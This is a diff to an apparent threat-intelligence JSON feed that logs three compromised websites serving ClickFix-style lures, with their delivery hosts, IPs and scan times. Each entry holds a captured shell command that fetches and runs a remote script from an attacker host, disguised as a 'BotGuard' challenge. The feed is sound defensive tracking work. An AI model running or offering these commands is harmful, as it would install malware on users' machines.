@@ -1801,5 +1801,50 @@
     ],
     "ReportId": "cmx2eozr80fsg0oml23nt8ndg",
     "ScannedAt": "2026-11-29T22:24:00.070000+00:00"
+  },
+  {
+    "UrlDomain": "lesfilmsdunenuit.fr",
+    "DeliveryUrl": [
+      "ck5k262u.bennettmusiclabs.com"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "5.135.23.164"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ck5k262u[.]bennettmusiclabs[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx2d1qd90e1u0omleu7nk6dn",
+    "ScannedAt": "2026-11-29T21:37:55.228000+00:00"
+  },
+  {
+    "UrlDomain": "www.pharmakeys.com",
+    "DeliveryUrl": [
+      "o98n39wi.aafilangkat.org"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "213.186.33.16"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'o98n39wi[.]aafilangkat[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx157bjp06j40oml87861ufz",
+    "ScannedAt": "2026-11-29T01:10:32.809000+00:00"
+  },
+  {
+    "UrlDomain": "modupar.com.br",
+    "DeliveryUrl": [
+      "gif40fpj.aafilangkat.org"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "192.185.217.14"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'gif40fpj[.]aafilangkat[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx141kim06200omlqwdq0w2h",
+    "ScannedAt": "2026-11-29T00:38:04.900000+00:00"
   }
 ]
